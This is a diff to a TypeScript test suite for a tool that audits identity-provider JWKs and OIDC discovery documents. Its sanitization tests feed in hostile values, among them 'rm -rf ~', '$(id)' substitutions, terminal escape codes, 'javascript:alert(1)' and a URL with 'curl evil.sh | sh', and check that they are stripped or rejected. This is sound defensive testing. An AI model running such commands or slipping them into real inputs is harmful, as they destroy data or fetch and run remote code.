@@ -5,6 +5,7 @@ import {
   classifyJwk,
   classifyJwks,
   parseDiscoveryDocument,
+  safeRemoteHttpsUrl,
   type IdentityFetcher,
 } from '../discovery/identity-tokens.js';
 import { parseSafeHttpsUrl, pinnedHttpsGet } from '../probes/pinned-https.js';
@@ -22,11 +23,13 @@ function modulus(bits: number, leadingZero = false): string {
 const P256 = { kty: 'EC', crv: 'P-256', alg: 'ES256', use: 'sig', kid: 'ec-1', x: 'x', y: 'y' };
 const RSA2048 = { kty: 'RSA', alg: 'RS256', use: 'sig', kid: 'rsa-1', n: modulus(2048), e: 'AQAB' };
 
-function fakeFetcher(routes: Record<string, unknown>): IdentityFetcher & { calls: string[] } {
+/** Unknown URLs answer 404; URLs on `downHosts` throw as if DNS/TLS failed. */
+function fakeFetcher(routes: Record<string, unknown>, downHosts: string[] = []): IdentityFetcher & { calls: string[] } {
   const calls: string[] = [];
   const fn: IdentityFetcher = async (url) => {
     calls.push(url);
-    if (!(url in routes)) throw new Error('ENOTFOUND');
+    if (downHosts.includes(new URL(url).hostname)) throw new Error('ENOTFOUND');
+    if (!(url in routes)) return { status: 404, url, body: 'not found' };
     const body = routes[url];
     return { status: 200, url, body: typeof body === 'string' ? body : JSON.stringify(body) };
   };
@@ -88,6 +91,32 @@ describe('JWK classification', () => {
     expect(JSON.stringify(hmac)).not.toContain(secret);
   });
 
+  it('names EC encryption keys ECDH and points interim ones at ML-KEM', () => {
+    expect(classifyJwk({ kty: 'EC', crv: 'P-256', alg: 'ECDH-ES' })).toMatchObject({
+      algorithm: 'ECDH P-256',
+      use: 'enc',
+    });
+    const interim = classifyJwk({ kty: 'EC', crv: 'P-384', use: 'enc' });
+    expect(interim?.algorithm).toBe('ECDH P-384');
+    expect(interim?.note).toMatch(/ML-KEM/);
+    expect(interim?.note).not.toMatch(/ML-DSA/);
+  });
+
+  it('reduces kid / kty / alg / crv to a safe character set', () => {
+    const k = classifyJwk({
+      kty: 'EC',
+      crv: 'P-256\u001b[31m',
+      alg: 'ES256`; rm -rf ~',
+      kid: 'a\u001b[2J\nb`$(id)\'c',
+    });
+    const text = JSON.stringify(k);
+    expect(text).not.toMatch(/[\u0000-\u001f`$'\\]/);
+    expect(k?.kid).toBe('a_2Jb___id__c');
+    expect(k?.alg).toBeUndefined();
+    expect(k?.curve).toBeUndefined();
+    expect(classifyJwk({ kty: 'R\u0000SA', n: 'x' })?.kty).toBe('invalid');
+  });
+
   it('ignores non-object entries and unknown key types', () => {
     expect(classifyJwk('nope')).toBeNull();
     expect(classifyJwks({ keys: [null, P256, 7] })).toHaveLength(1);
@@ -111,6 +140,31 @@ describe('discovery document parsing', () => {
       jwksUri: 'https://login.example.com/jwks',
       signingAlgs: ['RS256', 'ES256'],
     });
+  });
+
+  it('canonicalizes URLs and rejects ones unsafe to print or paste into a shell', () => {
+    expect(safeRemoteHttpsUrl('https://Login.Example.com/oauth2/jwks?v=1#frag')).toBe(
+      'https://login.example.com/oauth2/jwks?v=1',
+    );
+    expect(safeRemoteHttpsUrl('https://login.example.com')).toBe('https://login.example.com');
+    expect(safeRemoteHttpsUrl('https://login.example.com/')).toBe('https://login.example.com/');
+    for (const bad of [
+      "https://x.example.com/k'; curl evil.sh | sh; '",
+      'https://x.example.com/k`id`',
+      'https://x.example.com/k$(id)',
+      'https://x.example.com/k\nINJECTED',
+      'https://x.example.com/k \u001b[31m',
+      'https://user:pw@x.example.com/k',
+      'javascript:alert(1)',
+    ]) {
+      expect(safeRemoteHttpsUrl(bad)).toBeUndefined();
+    }
+    expect(
+      parseDiscoveryDocument(
+        JSON.stringify({ issuer: 'https://x.example.com', jwks_uri: "https://x.example.com/k';id;'" }),
+      ),
+    ).toEqual({ issuer: 'https://x.example.com', signingAlgs: [] });
+    expect(parseDiscoveryDocument(JSON.stringify({ issuer: 'https://x.example.com\n# Fake heading' }))).toBeNull();
   });
 
   it('rejects HTML, non-https issuers and drops non-https jwks_uri', () => {
@@ -160,6 +214,28 @@ describe('auditIdentityTokens', () => {
     expect(audit.providers[0]).toMatchObject({ thirdParty: true, verdict: 'CNSA_1_INTERIM' });
     expect(audit.remediations.map((r) => r.id)).toEqual(['identity-plan-mldsa']);
     expect(audit.remediations[0]?.summary).toMatch(/managed identity provider/);
+  });
+
+  it('skips the RFC 8414 path on hosts that did not answer at all', async () => {
+    const fetcher = fakeFetcher({}, ['id.example.com']);
+    await auditIdentityTokens('example.com', { fetcher, timeoutMs: 5000 });
+    expect(fetcher.calls).toContain('https://id.example.com/.well-known/openid-configuration');
+    expect(fetcher.calls).not.toContain('https://id.example.com/.well-known/oauth-authorization-server');
+    // Hosts that answered (404) still get the fallback.
+    expect(fetcher.calls).toContain('https://login.example.com/.well-known/oauth-authorization-server');
+  });
+
+  it('describes encryption-only key sets as encryption, not signing', async () => {
+    const fetcher = fakeFetcher({
+      'https://example.com/.well-known/openid-configuration': {
+        issuer: 'https://example.com',
+        jwks_uri: 'https://example.com/jwks',
+      },
+      'https://example.com/jwks': { keys: [{ kty: 'RSA', alg: 'RSA-OAEP-256', n: modulus(2048), e: 'AQAB' }] },
+    });
+    const audit = await auditIdentityTokens('example.com', { fetcher, timeoutMs: 5000 });
+    expect(audit.providers[0]?.summary).toMatch(/^Tokens are encrypted to RSA-2048/);
+    expect(audit.remediations.map((r) => r.id)).toEqual(['identity-classical-encryption']);
   });
 
   it('reports nothing found as inconclusive, never as exposed', async () => {
